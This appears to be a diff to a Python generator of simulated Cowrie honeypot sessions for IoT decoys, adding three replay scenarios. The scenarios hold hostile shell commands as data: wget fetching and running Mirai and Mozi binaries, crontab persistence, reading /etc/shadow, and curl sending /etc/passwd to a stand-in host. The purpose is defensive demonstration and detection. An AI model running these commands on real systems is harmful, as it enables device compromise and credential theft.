@@ -86,6 +86,41 @@ ATTACK_PROFILES: List[dict[str, Any]] = [
     },
 ]
 
+LIVE_SCENARIOS: dict[str, dict[str, Any]] = {
+    "mirai_arm7": {
+        "label": "Mirai ARM7 Dropper",
+        "protocol": "telnet",
+        "dst_port": 2223,
+        "sensor": "iot-cam-decoy-01",
+        "commands": [
+            "enable; system; shell; sh",
+            "cd /tmp; wget http://198.51.100.44/bins/mirai.arm7 -O .m; chmod +x .m; ./.m iot.cam",
+        ],
+    },
+    "mozi_persist": {
+        "label": "Mozi Crontab Persistence",
+        "protocol": "ssh",
+        "dst_port": 2222,
+        "sensor": "iot-router-decoy-02",
+        "commands": [
+            "uname -a; cat /proc/cpuinfo",
+            "busybox wget http://203.0.113.77:8080/mozi.m -O /tmp/mozi; chmod +x /tmp/mozi",
+            "echo '@reboot /tmp/mozi' >> /etc/crontab",
+        ],
+    },
+    "recon_exfil": {
+        "label": "Credential-Exfil Recon",
+        "protocol": "ssh",
+        "dst_port": 2222,
+        "sensor": "iot-nvr-decoy-03",
+        "commands": [
+            "uname -m; netstat -antp",
+            "cat /etc/passwd; cat /etc/shadow",
+            "curl -s http://203.0.113.91/exfil -d @/etc/passwd",
+        ],
+    },
+}
+
 
 def _make_ip(rng: random.Random, subnet: str = "192.168.56") -> str:
     return f"{subnet}.{rng.randint(10, 245)}"
@@ -230,19 +265,25 @@ def generate_cowrie_dataset(
     return events
 
 
-def make_live_replay_attack(src_ip: str = "192.168.56.99") -> List[dict[str, Any]]:
-    """Return a unique simulated Mirai-ARM7 attack session for the live demo button."""
+def make_live_replay_attack(
+    src_ip: str = "192.168.56.99",
+    attack_type: str = "mirai_arm7",
+) -> List[dict[str, Any]]:
+    """Return a unique simulated IoT attack session for the live 3-scenario sandbox."""
+    spec = LIVE_SCENARIOS.get(attack_type, LIVE_SCENARIOS["mirai_arm7"])
     now = datetime.now(timezone.utc)
     sid = f"hp-live-{now.strftime('%H%M%S')}-{uuid.uuid4().hex[:6]}"
-    return [
+    sensor = spec["sensor"]
+
+    events: List[dict[str, Any]] = [
         {
             "eventid": "cowrie.session.connect",
             "timestamp": now.isoformat(),
             "session": sid,
             "src_ip": src_ip,
-            "dst_port": 2223,
-            "protocol": "telnet",
-            "sensor": "iot-cam-decoy-01",
+            "dst_port": spec["dst_port"],
+            "protocol": spec["protocol"],
+            "sensor": sensor,
         },
         {
             "eventid": "cowrie.login.failed",
@@ -251,7 +292,7 @@ def make_live_replay_attack(src_ip: str = "192.168.56.99") -> List[dict[str, Any
             "src_ip": src_ip,
             "username": "root",
             "password": "xc3511",
-            "sensor": "iot-cam-decoy-01",
+            "sensor": sensor,
         },
         {
             "eventid": "cowrie.login.success",
@@ -260,42 +301,48 @@ def make_live_replay_attack(src_ip: str = "192.168.56.99") -> List[dict[str, Any
             "src_ip": src_ip,
             "username": "root",
             "password": "admin",
-            "sensor": "iot-cam-decoy-01",
-        },
-        {
-            "eventid": "cowrie.command.input",
-            "timestamp": (now + timedelta(seconds=3)).isoformat(),
-            "session": sid,
-            "src_ip": src_ip,
-            "input": "enable; system; shell; sh",
-            "sensor": "iot-cam-decoy-01",
-        },
-        {
-            "eventid": "cowrie.command.input",
-            "timestamp": (now + timedelta(seconds=5)).isoformat(),
-            "session": sid,
-            "src_ip": src_ip,
-            "input": "cd /tmp; wget http://198.51.100.44/bins/mirai.arm7 -O .m; chmod +x .m; ./.m iot.cam",
-            "sensor": "iot-cam-decoy-01",
-        },
-        {
-            "eventid": "cowrie.session.file_download",
-            "timestamp": (now + timedelta(seconds=6)).isoformat(),
-            "session": sid,
-            "src_ip": src_ip,
-            "url": "http://198.51.100.44/bins/mirai.arm7",
-            "outfile": "/tmp/.m",
-            "sensor": "iot-cam-decoy-01",
-        },
-        {
-            "eventid": "cowrie.session.closed",
-            "timestamp": (now + timedelta(seconds=8)).isoformat(),
-            "session": sid,
-            "src_ip": src_ip,
-            "duration": 8.0,
-            "sensor": "iot-cam-decoy-01",
+            "sensor": sensor,
         },
     ]
+
+    t_cmd = now + timedelta(seconds=3)
+    for idx, cmd in enumerate(spec["commands"]):
+        t_cmd = t_cmd + timedelta(seconds=2)
+        events.append(
+            {
+                "eventid": "cowrie.command.input",
+                "timestamp": t_cmd.isoformat(),
+                "session": sid,
+                "src_ip": src_ip,
+                "input": cmd,
+                "sensor": sensor,
+            }
+        )
+        url = _extract_first_url(cmd)
+        if url:
+            events.append(
+                {
+                    "eventid": "cowrie.session.file_download",
+                    "timestamp": (t_cmd + timedelta(milliseconds=500)).isoformat(),
+                    "session": sid,
+                    "src_ip": src_ip,
+                    "url": url,
+                    "outfile": f"/tmp/live_payload_{idx}",
+                    "sensor": sensor,
+                }
+            )
+
+    events.append(
+        {
+            "eventid": "cowrie.session.closed",
+            "timestamp": (t_cmd + timedelta(seconds=2)).isoformat(),
+            "session": sid,
+            "src_ip": src_ip,
+            "duration": round((t_cmd - now).total_seconds() + 2.0, 2),
+            "sensor": sensor,
+        }
+    )
+    return events
 
 
 if __name__ == "__main__":
